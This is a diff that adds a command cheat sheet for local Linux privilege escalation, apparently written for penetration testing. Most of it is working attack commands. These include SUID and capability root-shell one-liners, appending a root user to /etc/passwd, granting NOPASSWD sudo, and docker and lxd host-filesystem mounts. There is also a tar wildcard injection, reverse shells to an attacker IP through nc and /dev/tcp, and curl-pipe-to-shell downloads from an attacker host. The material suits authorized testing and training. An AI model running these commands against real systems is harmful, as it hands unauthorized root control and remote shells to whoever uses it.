@@ -1,0 +1,131 @@
+% privesc, linux, gtfobins
+@ vars-common
+
+; Local Linux privilege escalation. Run enumeration first, then check each
+; finding against GTFOBins (https://gtfobins.github.io). linpeas/pspy are not
+; installed — grab them onto the box when you need them:
+;   curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh
+;   pspy: https://github.com/DominicBreuker/pspy/releases  (watch cron without root)
+
+; ---- Quick enumeration ----
+
+# who am i, groups, sudo rights
+id; sudo -l
+
+# SUID binaries (check each on GTFOBins)
+find / -perm -4000 -type f 2>/dev/null
+
+# SGID binaries
+find / -perm -2000 -type f 2>/dev/null
+
+# file capabilities (cap_setuid=ep is gold)
+getcap -r / 2>/dev/null
+
+# writable files owned by root / writable dirs in PATH
+find / -writable -type f 2>/dev/null | grep -vE '^/(proc|sys)'
+
+# world-writable directories
+find / -type d -perm -0002 2>/dev/null
+
+# cron jobs (system + per-user) and scripts they call
+cat /etc/crontab; ls -la /etc/cron.* /var/spool/cron 2>/dev/null
+
+# listening services only on localhost (pivot/privesc candidates)
+ss -tlnp | grep 127.0.0.1
+
+# kernel / distro version (for kernel exploits)
+uname -a; cat /etc/os-release
+
+# readable credential-ish files
+grep -rniE 'password|passwd|secret|api[_-]?key' /etc /var/www /home /opt 2>/dev/null | head
+
+; ---- sudo ----
+
+# run a GTFOBins sudo-entry binary (example pattern; replace with the allowed one)
+sudo <binary> <gtfobins_args>
+
+# sudo with LD_PRELOAD (if env_keep+=LD_PRELOAD in sudo -l)
+sudo LD_PRELOAD=/tmp/x.so <allowed_binary>
+
+# CVE-2021-3156 (Baron Samedit) / CVE-2019-14287 (sudo -u#-1) — check `sudo --version`
+sudo -u#-1 <allowed_binary>
+
+; ---- SUID / capabilities exploitation ----
+
+# SUID GTFOBins pattern (e.g. find)
+find . -exec /bin/sh -p \; -quit
+
+# capability cap_setuid via python
+/usr/bin/python3 -c 'import os;os.setuid(0);os.system("/bin/sh")'
+
+; ---- Writable sensitive files ----
+
+# writable /etc/passwd -> add a root user (openssl passwd -1)
+echo "r00t:$(openssl passwd -1 Passw0rd!):0:0:root:/root:/bin/bash" >> /etc/passwd
+
+# writable /etc/sudoers.d -> grant NOPASSWD
+echo "$(whoami) ALL=(ALL) NOPASSWD:ALL" > /etc/sudoers.d/pwn
+
+; ---- PATH hijack (script calls a binary by name, dir writable) ----
+
+# drop a malicious binary earlier in PATH
+echo -e '#!/bin/bash\n/bin/bash -p' > /tmp/<binary>; chmod +x /tmp/<binary>; export PATH=/tmp:$PATH
+
+; ---- NFS no_root_squash (mountable share, root kept) ----
+
+# on attacker: mount, drop a root-SUID shell (needs nfs-common: apt install nfs-common)
+sudo mount -t nfs <ip>:<export> /mnt/nfs && cp /bin/bash /mnt/nfs/sh && chmod +xs /mnt/nfs/sh
+
+; ---- Enumeration helper (download onto box) ----
+
+# linpeas straight to the box (needs outbound; or transfer via file-transfer sheet)
+curl -L http://<attacker_ip>:8000/linpeas.sh | sh
+
+; Enum scripts to host and transfer (none installed by default):
+;   linpeas.sh  : github.com/peass-ng/PEASS-ng  (the go-to)
+;   LinEnum.sh  : github.com/rebootuser/LinEnum
+;   lse.sh      : github.com/diego-treitos/linux-smart-enumeration  (-l1 / -l2 detail)
+;   pspy64      : github.com/DominicBreuker/pspy  (watch processes/cron without root)
+;   unix-privesc-check : on Kali at /usr/bin, or github.com/pentestmonkey
+
+; ---- Sudo / GTFOBins extras ----
+
+# list sudo version (match against known CVEs)
+sudo --version | head -1
+
+# sudo as another non-root user (then chain again)
+sudo -u <user> <binary>
+
+# LD_LIBRARY_PATH / env_keep abuse (if shown in sudo -l)
+sudo LD_LIBRARY_PATH=/tmp <allowed_binary>
+
+; ---- Group-based escalation ----
+
+# member of 'docker' -> mount host fs as root in a container
+docker run -v /:/mnt --rm -it alpine chroot /mnt sh
+
+# member of 'lxd'/'lxc' -> mount host via a privileged container (lxd-alpine image)
+lxc init alpine r -c security.privileged=true && lxc config device add r d disk source=/ path=/mnt/root recursive=true && lxc start r && lxc exec r sh
+
+# member of 'disk' -> read any file via debugfs
+debugfs /dev/sda1
+
+; ---- Cron / wildcard / tar injection ----
+
+# root cron runs `tar * ` in a writable dir -> drop checkpoint payload files
+echo 'mkfifo /tmp/f;cat /tmp/f|bash -i 2>&1|nc <attacker_ip> 443 >/tmp/f' > shell.sh
+touch -- '--checkpoint=1'; touch -- '--checkpoint-action=exec=sh shell.sh'
+
+# writable systemd service / timer -> set ExecStart, then (restart handled by root)
+printf '[Service]\nExecStart=/bin/bash -c "bash -i >& /dev/tcp/<attacker_ip>/443 0>&1"\n' >> <writable_service>
+
+; ---- Kernel / local CVEs (confirm version first, exploit only if authorized) ----
+; PwnKit  CVE-2021-4034  pkexec        -> github.com/ly4k/PwnKit (single binary)
+; DirtyPipe CVE-2022-0847 (5.8-5.16)   -> AlexisAhmed/CVE-2022-0847-DirtyPipe-Exploits
+; DirtyCow  CVE-2016-5195 (<4.8.3)     -> FireFart/dirtycow (dirty.c -> adds root user)
+; Sudo Baron Samedit CVE-2021-3156     -> blasty/CVE-2021-3156
+; polkit/pkexec present? check:  ls -l $(which pkexec)   (SUID + vulnerable version)
+
+# Watson-style kernel-exploit matching from uname (linux-exploit-suggester)
+; les.sh: github.com/The-Z-Labs/linux-exploit-suggester  -> ./les.sh
+curl -L http://<attacker_ip>:8000/les.sh | bash
